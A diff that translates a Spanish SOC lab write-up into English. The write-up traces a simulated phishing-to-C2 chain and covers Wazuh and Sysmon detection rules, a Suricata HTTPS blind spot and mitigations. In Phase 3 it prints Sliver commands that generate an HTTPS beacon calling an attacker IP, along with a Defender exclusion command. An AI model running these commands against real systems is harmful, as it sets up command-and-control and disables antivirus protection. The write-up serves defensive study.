@@ -1,108 +1,76 @@
-# Cadena de Infección: Phishing → Ejecución → C2 — Análisis Blue Team
+# Infection Chain: Phishing → Execution → C2 — Blue Team Analysis
 
-> Cadena Delivery → Execution → Command & Control documentada de punta a punta, desde la perspectiva del SOC: qué detecta el SIEM, qué se le escapa y cómo se cierra cada brecha.
+> A full Delivery → Execution → Command & Control chain, documented from the SOC side: what the SIEM catches, what it misses, and how each gap was closed.
 
-Este escenario reproduce, en un entorno controlado y segmentado, la cadena de infección más frecuente que investiga un analista SOC: un documento de Office con macro que ejecuta un proceso hijo, que a su vez establece un canal de C2 hacia la infraestructura del atacante. El hallazgo central: el beacon fue detectado en la capa de endpoint (Sysmon + regla Wazuh) pero resultó invisible para el IDS de red (Suricata) por ir cifrado sobre HTTPS —una demostración empírica de por qué la detección de C2 exige defensa en profundidad y no puede depender solo de firmas de red.
+This scenario runs the most common infection chain a SOC analyst sees, inside a controlled and segmented lab: an Office document with a macro that starts a child process, which then opens a C2 channel back to the attacker. The main finding: the beacon was caught on the endpoint layer (Sysmon + a Wazuh rule) but the network IDS (Suricata) never saw it, because the traffic was encrypted with HTTPS. That is a working example of why C2 detection needs more than one layer and cannot rely on network signatures alone.
 
-Para ver por qué el beacon cruzó pfSense sin que Suricata lo detectara, revisá [cómo está segmentada la red y dónde inspecciona el IDS](https://github.com/thomas-cybersec/Projects/tree/main/home-soc-lab).
-
----
-## Resumen ejecutivo
-
-Este escenario reproduce, en un entorno controlado y segmentado, la cadena de
-infección más frecuente que investiga un analista SOC: un documento de Office con
-macro que ejecuta un proceso hijo, el cual establece un canal de Command & Control
-(C2) hacia la infraestructura del atacante.
-
-El foco no es el ataque, sino la **detección**. Para cada eslabón de la cadena se
-documenta qué telemetría se genera, qué reglas del SIEM se activan (y cuáles no), y
-qué reglas personalizadas fue necesario escribir para cerrar las brechas
-identificadas.
-
-**Resultado principal:** el beacon C2 fue detectado en la capa *endpoint* (Sysmon +
-regla Wazuh personalizada), pero resultó **invisible para el IDS de red (Suricata)**
-debido al cifrado HTTPS del canal. Ese contraste demuestra empíricamente por qué la
-detección de C2 moderna exige defensa en profundidad y no puede depender únicamente
-de firmas de red.
-
-**Nota de alcance (honestidad del escenario):** el laboratorio no incluye servidor
-de correo, filtro de mail ni usuario víctima real. La etapa de *delivery* está
-**simulada**: se asume una entrega exitosa y el foco es la detección
-**post-ejecución**. La descripción precisa es "simulación post-delivery → ejecución →
-C2 → detección".
+To see why the beacon crossed pfSense without Suricata noticing, check [how the network is segmented and where the IDS inspects traffic](https://github.com/thomas-cybersec/Projects/tree/main/home-soc-lab).
 
 ---
 
+## Executive summary
 
+The focus here is not the attack, it is the **detection**. For every step in the chain this document records what telemetry it produces, which SIEM rules fire (and which do not), and what custom rules had to be written to close the gaps.
 
-**Política de firewall.** Política base **default deny** entre todas
-las zonas; solo se permite lo que tiene sentido para el caso de uso. Reglas efectivas
-en REDDMZ durante la fase C2:
+**Main result:** the C2 beacon was caught on the *endpoint* layer (Sysmon + a custom Wazuh rule), but it was **invisible to the network IDS (Suricata)** because the channel was encrypted with HTTPS. That contrast shows why modern C2 detection needs layers and cannot depend on network signatures alone.
 
-| # | Proto | Origen | Destino | Puerto | Propósito |
+**Scope note.** The lab has no mail server, no mail filter and no real victim user. The *delivery* step is **simulated**: we assume the mail got through, and the focus is detection **after execution**. The accurate description is "post-delivery simulation → execution → C2 → detection".
+
+---
+
+## Network and firewall setup
+
+**Firewall policy.** The base policy is **default deny** between all zones; only what the use case needs is allowed. Rules in effect on REDDMZ during the C2 phase:
+
+| # | Proto | Source | Destination | Port | Purpose |
 |---|---|---|---|---|---|
-| 1 | TCP | 192.168.20.10 | 192.168.30.10 (Wazuh) | 1514–1515 | Telemetría agente → manager |
-| 2 | TCP | 192.168.20.10 | 192.168.10.10 (Kali) | 443 | Ruta del beacon C2 |
+| 1 | TCP | 192.168.20.10 | 192.168.30.10 (Wazuh) | 1514–1515 | Agent telemetry → manager |
+| 2 | TCP | 192.168.20.10 | 192.168.10.10 (Kali) | 443 | C2 beacon path |
 
 ---
 
-## Fase 1 — Diseño del escenario y aislamiento de red
+## Phase 1 — Scenario design and network isolation
 
-### Decisiones de diseño
+### Design decisions
 
-**Atacante (Kali) como zona interna ATK, no en la WAN.** Entre zonas internas pfSense
-solo rutea (no aplica NAT), de modo que Suricata observa el tráfico del beacon
-*pre-NAT*, conservando la IP real del host comprometido (`192.168.20.10`). Esto
-permite correlacionar directamente la alerta de red con el evento de endpoint del
-mismo host. Además, sin ruta hacia la WAN durante la fase C2, la contención es
-estructural.
+**The attacker (Kali) sits in an internal ATK zone, not on the WAN.** Between internal zones pfSense only routes, it does not apply NAT. So Suricata sees the beacon traffic *before NAT*, with the real IP of the compromised host (`192.168.20.10`). That makes it easy to match the network alert with the endpoint event from the same host. On top of that, with no route to the WAN during the C2 phase, containment is built into the design.
 
-**Estado de Defender: actualizado y con versión fijada.** Para que la afirmación "el
-endpoint detecta el implante" sea reproducible y defendible, se actualizó Defender.
+**Defender state: updated, with the version written down.** So that the claim "the endpoint detects the implant" can be repeated and defended, Defender was updated first.
 
 ```
 AMEngineVersion : 1.1.26070.7   | AMProductVersion : 4.18.26070.9 | AntivirusSignatureVersion : 1.457.96.0  
 ```
 
-### Validación 
+### Validation
 
-**Contención de trafico (desde el WinSrv):**
+**Traffic containment (from WinSrv):**
 
 ```powershell
 Test-NetConnection 8.8.8.8 -Port 443
-# TcpTestSucceeded : False   → la víctima NO sale a Internet (contención OK)
+# TcpTestSucceeded : False   → the victim does NOT reach the Internet (containment OK)
 ```
 
-**Ruta del beacon (desde el WinSrv):**
+**Beacon path (from WinSrv):**
 
 ```powershell
 Test-NetConnection 192.168.10.10 -Port 443
-# Sin listener en Kali → False (el host responde RST: puerto cerrado)
-# Con listener activo  → True  (handshake TCP completo)
+# No listener on Kali → False (the host replies RST: port closed)
+# Listener running    → True  (full TCP handshake)
 ```
 
-> **Aprendizaje técnico — por qué da `False` sin listener.** `Test-NetConnection`
-> realiza una prueba TCP de extremo a extremo: requiere el *three-way handshake*
-> completo, que no puede cerrarse si no hay un puerto en escucha del otro lado. Por
-> eso reporta `False` sin listener aunque el firewall permita el tráfico. Es decir,
-> valida **conectividad de sesión**, no solo que la regla de firewall exista.
+> **Why it returns `False` with no listener.** `Test-NetConnection` runs an end-to-end TCP test: it needs the full *three-way handshake*, which cannot complete if nothing is listening on the other side. That is why it reports `False` even when the firewall allows the traffic. In other words, it checks that a **session can be established**, not just that a firewall rule exists.
 
+### Getting Defender ready
 
-### Preparación de Defender
-
-La actualización de firmas exigió salida temporal a Internet. Como el WinSrv está en
-default-deny, se abrió de forma temporal la salida (DNS + HTTPS) para actualizar
-Defender y se **cerró inmediatamente después**, revalidando la contención
+Updating the signatures needed temporary Internet access. Since WinSrv is default-deny, outbound DNS and HTTPS were opened for a short while to update Defender, then **closed right after**, and containment was checked again.
 
 ---
 
-## Fase 2 — Delivery y Ejecución
+## Phase 2 — Delivery and Execution
 
-### Macro de demostración (benigno)
+### Demo macro (harmless)
 
-Se instaló Microsoft Office en el WinSrv para poder utilizar macros dentro del propio
-Word, y se creó un documento habilitado para macros (`Lab_Demo_Delivery.docm`) con el
-siguiente macro **estrictamente de demostración**:
+Microsoft Office was installed on WinSrv so macros could run inside Word itself, and a macro-enabled document (`Lab_Demo_Delivery.docm`) was created with this **demo-only** macro:
 
 ```vba
 Private Sub Document_Open()
@@ -114,19 +82,15 @@ Private Sub Document_Open()
 End Sub
 ```
 
-El macro lanza un `powershell.exe` visible. Su único propósito es **reproducir el
-árbol de procesos** `winword.exe → powershell.exe`, que a nivel de telemetría de
-endpoint es idéntico al de un macro armado (Sysmon EID 1, sea el macro benigno o malicioso).
+The macro opens a visible `powershell.exe`. Its only job is to **reproduce the process tree** `winword.exe → powershell.exe`, which in endpoint telemetry looks exactly the same as a weaponized macro (Sysmon EID 1, whether the macro is harmless or not).
 
-![Código del macro en el editor VBA](img/02-macro-vba.png)
+![Macro code in the VBA editor](img/02-macro-vba.png)
 
-*Código del macro en el editor VBA.*
+*Macro code in the VBA editor.*
 
-### Sysmon EID 1 y regla personalizada 100200
+### Sysmon EID 1 and custom rule 100200
 
-La apertura del documento y la habilitación del contenido solamente generaron el evento Sysmon EID 1 esperado,
-pero la regla no fue elevada en wazuh. Por eso se creó la siguiente regla personalizada.
-
+Opening the document and enabling content produced the expected Sysmon EID 1 event, but Wazuh never raised it to an alert. So this custom rule was written.
 
 ```xml
 <rule id="100200" level="12">
@@ -138,72 +102,51 @@ pero la regla no fue elevada en wazuh. Por eso se creó la siguiente regla perso
 </rule>
 ```
 
-Tras reiniciar el manager y reejecutar el macro, la regla **100200 (nivel 12)** se
-activó correctamente.
+After restarting the manager and running the macro again, rule **100200 (level 12)** fired as expected.
 
-![Alerta 100200 en Security Events](img/02-alerta-100200.png)
+![Alert 100200 in Security Events](img/02-alerta-100200.png)
 
 ---
 
-## Fase 3 — Command & Control (Sliver)
+## Phase 3 — Command & Control (Sliver)
 
-El servidor C2 se montó en Kali instalando **Sliver** (build `devel` de los repos).
-Se levantó un listener HTTPS y se generó el implante para Windows:
+The C2 server was set up on Kali by installing **Sliver** (the `devel` build from the repos). An HTTPS listener was started and the Windows implant was generated:
 
 ```
-# Listener (dentro de sliver-server):
+# Listener (inside sliver-server):
 https --lhost 192.168.10.10 --lport 443
 
-# Generación del implante:
+# Implant generation:
 generate beacon --http 192.168.10.10:443 --os windows --arch amd64 --save /home/kali
 ```
 
-El binario resultante (`ACCURATE_EXCHANGE`) se **renombró a `implante2.exe`** y se
-transfirió al WinSrv por HTTP desde la infraestructura del atacante
-(`python3 -m http.server`), el mismo mecanismo que emplearía un dropper real (T1105).
+The resulting binary (`ACCURATE_EXCHANGE`) was **renamed to `implante2.exe`** and moved to WinSrv over HTTP from the attacker machine (`python3 -m http.server`), the same way a real dropper would do it (T1105).
 
-**Al tocar disco, Defender detectó y eliminó el implante en tiempo real**
-(`Test-Path → False`), identificándolo como **`Trojan:Win32/Gracing.I`** (severidad
-5). La detección quedó también en el SIEM con la regla **92207 (nivel 12)**. El
-implante Sliver sin ofuscación adicional fue así detectado por la capa endpoint
-**antes de ejecutarse**, con la versión de firmas fijada en la Fase 1.
+**The moment it touched disk, Defender caught and deleted the implant in real time** (`Test-Path → False`), flagging it as **`Trojan:Win32/Gracing.I`** (severity 5). The detection also reached the SIEM through rule **92207 (level 12)**. So a Sliver implant with no extra obfuscation was caught by the endpoint layer **before it ever ran**, with the signature version pinned back in Phase 1.
 
-![detección Trojan:Win32/Gracing.I](img/03-defender-gracing.png)
+![Trojan:Win32/Gracing.I detection](img/03-defender-gracing.png)
 
-Para poder analizar las capas posteriores (el C2 en ejecución), fue necesario crear
-una **exclusión de Defender** que simula un implante que LOGRÓ EVADIR EL ANTIVIRUS:
+To analyze the later layers (the C2 actually running), a **Defender exclusion** was needed, standing in for an implant that MANAGED TO EVADE THE ANTIVIRUS:
 
 ```powershell
 Add-MpPreference -ExclusionPath "C:\Users\Public"
 ```
 
-> **Honestidad del escenario.** La exclusión es artificial (la introdujo el analista,
-> no la evadió el implante). En un ataque real esto se lograría mediante
-> ofuscación/packing. Es una **precondición de entorno documentada**, no una acción
-> del atacante: se simula el caso post-evasión para poder analizar la defensa en
-> profundidad. No se afirma que Sliver evada Defender —no lo hace: fue detectado como
-> `Gracing.I`—.
+> **What is real and what is not.** The exclusion is artificial: the analyst added it, the implant did not evade anything. In a real attack this would be done with obfuscation or packing. It is a **lab condition, written down on purpose**, not an attacker action: it simulates the post-evasion case so the deeper layers can be studied. Nothing here claims that Sliver evades Defender — it does not: it was caught as `Gracing.I`.
 
-Con la exclusión activa, el implante ejecutó y estableció el canal C2: beacon
-`ACCURATE_EXCHANGE`, transporte http(s), callback desde `192.168.20.10` hacia
-`192.168.10.10:443` con jitter ~60s.
+With the exclusion in place, the implant ran and opened the C2 channel: beacon `ACCURATE_EXCHANGE`, http(s) transport, callback from `192.168.20.10` to `192.168.10.10:443` with jitter around 60s.
 
-![consola Sliver con el beacon activo](img/03-beacon-vivo.png)
+![Sliver console with the live beacon](img/03-beacon-vivo.png)
 
 ---
 
-## Fase 4 — Detección del Command & Control
+## Phase 4 — Detecting the Command & Control
 
-### Sysmon EID 3 y regla personalizada 100201
+### Sysmon EID 3 and custom rule 100201
 
-Cada callback del beacon generó un evento Sysmon EID 3 (conexión saliente del proceso
-`implante2.exe` hacia `192.168.10.10:443`). Los timestamps mostraron una **cadencia
-regular con jitter (~60–75 s)**, la firma temporal característica de un C2 (un latido
-rítmico, no una conexión aislada).
+Every beacon callback produced a Sysmon EID 3 event (outbound connection from `implante2.exe` to `192.168.10.10:443`). The timestamps showed a **steady rhythm with jitter (~60–75 s)**, the timing pattern of a C2 — a regular heartbeat, not a one-off connection.
 
-Igual que con el EID 1, **el evento se registró en Sysmon (Windows), pero no apareció
-como alerta en Wazuh nuevamente.** La causa: Wazuh clasifica el EID 3 en **nivel 0 (silenciado)**
-por defecto, y solo lo eleva para casos específicos (RDP y WinRM). Por ese motivo se creó una regla personalizada
+Same as with EID 1, **the event was logged by Sysmon on Windows but did not show up as an alert in Wazuh.** The reason: Wazuh puts EID 3 at **level 0 (silenced)** by default, and only raises it for specific cases (RDP and WinRM). So another custom rule was written.
 
 ```xml
 <rule id="100201" level="12">
@@ -215,152 +158,101 @@ por defecto, y solo lo eleva para casos específicos (RDP y WinRM). Por ese moti
 </rule>
 ```
 
-La regla **100201 (nivel 12)** se activó repetidamente —una alerta por cada callback—,
-elevando el evento silenciado a alerta visible con las IPs de origen/destino y mapeo
-T1071.
+Rule **100201 (level 12)** fired over and over — one alert per callback — turning a silenced event into a visible alert with source and destination IPs and the T1071 mapping.
 
-![alertas 100201 con cadencia de beacon](img/04-alerta-100201.png)
+![100201 alerts showing the beacon rhythm](img/04-alerta-100201.png)
 
-### Suricata — El punto ciego del HTTPS
+### Suricata — the HTTPS blind spot
 
-Se desplegó Suricata en pfSense sobre la interfaz REDDMZ en modo IDS (sin bloqueo,
-para no interrumpir el C2 en observación), con los rulesets ET Open y ABUSE.ch SSL
-Blacklist activados.
+Suricata was deployed on pfSense over the REDDMZ interface in IDS mode (no blocking, so the C2 under observation would not be cut off), with the ET Open and ABUSE.ch SSL Blacklist rulesets enabled.
 
-Suricata no generó ninguna alerta del C2. El canal viaja cifrado (HTTPS/TLS).
-En un entorno real, la visibilidad se recuperaría con **SSL/TLS Inspection**) 
-mediante un NGFW o proxy de intercepción, con sus trade-offs
+Suricata produced no alert for the C2. The channel is encrypted (HTTPS/TLS). In a real environment, visibility would come back with **SSL/TLS inspection** through an NGFW or an intercepting proxy, with the trade-offs that brings.
 
-![alertas de Suricata sin el beacon entre ellas](img/04-suricata-alerts.png)
+![Suricata alerts, with the beacon missing from them](img/04-suricata-alerts.png)
 
-### El mismo beacon, dos capas
+### The same beacon, two layers
 
-| Capa | Mecanismo | ¿Detecta? | Motivo |
+| Layer | Mechanism | Detected? | Why |
 |---|---|---|---|
-| **Endpoint** | Sysmon EID 3 + regla 100201 | ✅ Sí | Opera en el host, ve proceso y destino, independiente del cifrado |
-| **Red** | Suricata IDS (pasivo) | ❌ No | El HTTPS oculta el payload; sin TLS decrypt no hay firma que coincida |
+| **Endpoint** | Sysmon EID 3 + rule 100201 | ✅ Yes | Runs on the host, sees the process and the destination, encryption does not matter |
+| **Network** | Suricata IDS (passive) | ❌ No | HTTPS hides the payload; with no TLS decryption there is no signature to match |
 
-Este contraste es la justificación de la defensa en profundidad: un SOC con solo IDS
-de red estaría ciego a este C2; la capa endpoint sostiene la detección.
-
----
-
-## Limitaciones y honestidad del escenario
-
-- **Delivery simulada.** No hay servidor de correo ni usuario víctima; se asume
-  entrega exitosa. Descripción precisa: "simulación post-delivery → ejecución → C2 →
-  detección".
-- **Macro benigno.** Solo produce el árbol de procesos; no incluye dropper. A nivel de
-  telemetría de endpoint es indistinguible de un macro armado.
-- **Exclusión de Defender artificial.** Precondición de entorno para analizar las
-  capas posteriores; no representa una evasión real del implante (detectado como
-  `Gracing.I`).
-- **C2 hacia IP privada.** La zona ATK representa el segmento externo/no confiable; en
-  producción el C2 resolvería a una IP pública. Convención estándar de laboratorio.
+This contrast is the case for layered defense: a SOC with only a network IDS would be blind to this C2. The endpoint layer is what holds the detection up.
 
 ---
 
-## Conclusiones
+## Limits of this scenario
 
-El escenario reproduce y detecta una cadena de infección completa, y su valor reside
-en el análisis de las brechas: se identificaron y cerraron dos gaps de detección en la
-capa endpoint (reglas 100200 y 100201) y se demostró empíricamente el punto ciego de
-la detección de red frente a C2 cifrado. El conjunto ilustra tres principios de
-operación de un SOC:
-
-1. **Modelo de dos compuertas** — que un evento se genere en Sysmon no implica que se
-   eleve a alerta en el SIEM; son procesos independientes. Ambas detecciones de este
-   escenario cruzaban la primera compuerta pero se detenían en la segunda hasta
-   escribir las reglas 100200 y 100201.
-2. **Nivel de alerta ≠ severidad real** — el razonamiento del analista sobre la
-   evidencia cruda prima sobre el número de severidad (caso 92213).
-3. **Defensa en profundidad** — la capa endpoint detectó lo que la red no pudo ver por
-   el cifrado.
+- **Delivery is simulated.** There is no mail server and no victim user; successful delivery is assumed. The accurate description is "post-delivery simulation → execution → C2 → detection".
+- **The macro is harmless.** It only produces the process tree, it carries no dropper. In endpoint telemetry it is indistinguishable from a weaponized macro.
+- **The Defender exclusion is artificial.** It is a lab condition set up to study the later layers, not a real evasion by the implant (which was caught as `Gracing.I`).
+- **The C2 points at a private IP.** The ATK zone stands in for the external, untrusted segment; in production the C2 would resolve to a public IP. This is a standard lab convention.
 
 ---
 
-## Marco MITRE ATT&CK
+## Conclusions
 
-Mapeo de la cadena completa, ordenado según la secuencia del ataque:
+The scenario reproduces and detects a full infection chain, and its value is in the gap analysis: two endpoint detection gaps were found and closed (rules 100200 and 100201), and the blind spot of network detection against encrypted C2 was shown in practice. Together they illustrate three principles of SOC work:
 
-| Orden | Técnica | ID | Etapa en el escenario |
+1. **Two gates** — an event showing up in Sysmon does not mean it becomes an alert in the SIEM; those are two separate things. Both detections in this scenario passed the first gate and stopped at the second until rules 100200 and 100201 were written.
+2. **Alert level is not real severity** — the analyst's reasoning over the raw evidence comes before the severity number.
+3. **Layered defense** — the endpoint layer caught what the network could not see because of encryption.
+
+---
+
+## MITRE ATT&CK mapping
+
+The full chain, in the order the attack ran:
+
+| Order | Technique | ID | Stage in the scenario |
 |---|---|---|---|
-| 1 | Phishing | T1566 | Delivery (simulada) |
-| 2 | User Execution: Malicious File | T1204.002 | Apertura del `.docm` y habilitación del macro |
-| 3 | Command and Scripting Interpreter: PowerShell | T1059.001 | Proceso hijo `powershell.exe` |
-| 4 | Ingress Tool Transfer | T1105 | Transferencia del implante desde el atacante |
-| 5 | Application Layer Protocol (C2) | T1071 | Beacon Sliver sobre HTTPS |
-| — | Valid Accounts | T1078 | Contexto (mapeo del intento de logon fallido) |
+| 1 | Phishing | T1566 | Delivery (simulated) |
+| 2 | User Execution: Malicious File | T1204.002 | Opening the `.docm` and enabling the macro |
+| 3 | Command and Scripting Interpreter: PowerShell | T1059.001 | Child process `powershell.exe` |
+| 4 | Ingress Tool Transfer | T1105 | Moving the implant from the attacker machine |
+| 5 | Application Layer Protocol (C2) | T1071 | Sliver beacon over HTTPS |
+| — | Valid Accounts | T1078 | Context (mapping of the failed logon attempt) |
 
 ---
 
-## Apéndice — Referencia técnica
+## Appendix — Technical reference
 
-**Reglas personalizadas escritas**
+**Custom rules written**
 
-| ID | Nivel | Grupo | Condición | MITRE |
+| ID | Level | Group | Condition | MITRE |
 |---|---|---|---|---|
 | 100200 | 12 | sysmon_event1 | parentImage=winword.exe AND image=powershell.exe | T1204.002, T1059.001 |
 | 100201 | 12 | sysmon_event3 | image=implante2.exe AND destinationPort=443 | T1071 |
 
-## Fase final SOC
+## Final SOC phase
 
-### Mitigación — cómo contrarrestar este ataque en producción
+### Mitigation — how to stop this attack in production
 
-El laboratorio se configuró deliberadamente con condiciones favorables al atacante
-(macros habilitadas, exclusión de Defender, sin filtrado de correo) para poder
-observar la cadena de detección completa. En un entorno productivo, varios de estos
-controles habrían **frenado o detectado el ataque mucho antes de llegar al C2**. La
-defensa se organiza por etapa de la cadena.
+The lab was set up on purpose with conditions that favour the attacker (macros enabled, a Defender exclusion, no mail filtering) so the whole detection chain could be watched. In a real environment, several of these controls would have **stopped or caught the attack long before it reached the C2**. The defenses below are grouped by stage of the chain.
 
-**1. Delivery — bloquear el vector de entrada**
+**1. Delivery — block the way in**
 
-El control más efectivo es evitar que el documento llegue y se ejecute:
+The most effective control is keeping the document from arriving and running at all:
 
-- **Filtrado de correo y sandboxing.** Un gateway de correo (Defender for Office 365,
-  Proofpoint, etc.) detona los adjuntos en sandbox antes de la entrega, bloqueando el
-  `.docm` malicioso antes de que el usuario lo vea.
-- **Mark of the Web (MOTW) y Protected View.** Los documentos descargados de Internet
-  o recibidos por mail se abren en Vista Protegida y con macros bloqueadas por
-  defecto. Microsoft bloquea macros VBA en archivos con MOTW desde 2022 — esto por sí
-  solo frena la mayoría de los `.docm` que llegan por correo.
-- **Concientización del usuario.** El eslabón T1204.002 depende de que la víctima
-  habilite el contenido. La capacitación anti-phishing reduce la tasa de clicks.
+- **Mail filtering and sandboxing.** A mail gateway (Defender for Office 365, Proofpoint, and others) detonates attachments in a sandbox before delivery, blocking the malicious `.docm` before the user ever sees it.
+- **Mark of the Web (MOTW) and Protected View.** Documents downloaded from the Internet or received by mail open in Protected View with macros blocked by default. Microsoft has blocked VBA macros in files with MOTW since 2022 — that alone stops most `.docm` files that arrive by mail.
+- **User awareness.** The T1204.002 step depends on the victim enabling content. Anti-phishing training brings the click rate down.
 
-**2. Ejecución — impedir que el macro corra**
+**2. Execution — stop the macro from running**
 
-Si el documento igual llega, se corta la ejecución:
+If the document gets through anyway, cut the execution:
 
-- **Deshabilitar macros por GPO.** "Block macros from running in Office files from the
-  Internet" (`User Configuration → Administrative Templates → Microsoft Word → Macro
-  Settings`). Es el control más directo contra este escenario.
-- **Attack Surface Reduction (ASR).** Las reglas ASR de Defender bloquean
-  específicamente que las aplicaciones de Office creen procesos hijos ("Block all
-  Office applications from creating child processes"). Esta regla **habría cortado el
-  `winword → powershell` en origen**, antes de generar siquiera el árbol de procesos.
-- **Constrained Language Mode + AMSI.** Limitan lo que PowerShell puede ejecutar y
-  fuerzan que el contenido des-ofuscado pase por Defender en memoria antes de correr.
+- **Disable macros by GPO.** "Block macros from running in Office files from the Internet" (`User Configuration → Administrative Templates → Microsoft Word → Macro Settings`). This is the most direct control against this scenario.
+- **Attack Surface Reduction (ASR).** Defender's ASR rules specifically block Office applications from creating child processes ("Block all Office applications from creating child processes"). This rule **would have cut `winword → powershell` at the source**, before the process tree was ever created.
+- **Constrained Language Mode + AMSI.** They limit what PowerShell can run and force deobfuscated content through Defender in memory before it executes.
 
-**3. Command & Control — cortar el canal**
+**3. Command & Control — cut the channel**
 
-Si el implante llega a ejecutarse, se ataca el C2:
+If the implant does run, go after the C2:
 
-- **No permitir salida directa a Internet desde endpoints.** Todo el tráfico saliente
-  debería pasar por un proxy que autentique, registre y filtre por reputación de
-  destino. Un beacon hacia una IP o dominio desconocido se bloquea o alerta.
-- **Filtrado de egress por firewall.** Reglas de salida restrictivas (default-deny
-  también hacia afuera) impiden que un host comprometido alcance un C2 arbitrario. En
-  el laboratorio, la contención estructural cumplió este rol.
-- **SSL/TLS Inspection (break-and-inspect).** Resuelve el punto ciego documentado en
-  la Fase 4: descifra el tráfico en el perímetro para que el IDS pueda inspeccionar el
-  payload del beacon, con los trade-offs ya mencionados (privacidad, rendimiento,
-  certificate pinning).
-- **Exclusiones de AV mínimas y auditadas.** La exclusión de `C:\Users\Public` usada
-  en el lab (de forma artificial y documentada) es exactamente el tipo de
-  configuración que un atacante busca. En producción, las exclusiones deben ser
-  mínimas, justificadas y auditadas.
+- **No direct Internet access from endpoints.** All outbound traffic should go through a proxy that authenticates, logs and filters by destination reputation. A beacon heading to an unknown IP or domain gets blocked or alerted on.
+- **Egress filtering on the firewall.** Restrictive outbound rules (default-deny on the way out too) keep a compromised host from reaching an arbitrary C2. In this lab, the containment design did that job.
+- **SSL/TLS inspection (break-and-inspect).** This is the answer to the blind spot from Phase 4: it decrypts traffic at the perimeter so the IDS can inspect the beacon payload, with the trade-offs already mentioned (privacy, performance, certificate pinning).
+- **Minimal, audited AV exclusions.** The `C:\Users\Public` exclusion used in the lab (artificially, and documented as such) is exactly the kind of setting an attacker looks for. In production, exclusions should be few, justified and audited.
 
-**Resumen — dónde se habría cortado la cadena.** En un entorno endurecido, la regla
-ASR "Office no crea procesos hijos" o el bloqueo de macros por GPO habrían frenado el
-ataque en la **Fase 2**, sin llegar nunca al C2. Esto refuerza el principio de defensa
-en profundidad: cuantos más controles en capas, antes se rompe la cadena.
+**Where the chain would have broken.** In a hardened environment, the ASR rule "Office must not create child processes" or the macro block by GPO would have stopped the attack in **Phase 2**, and it would never have reached the C2. That is the point of layered defense: the more controls you stack, the earlier the chain breaks.
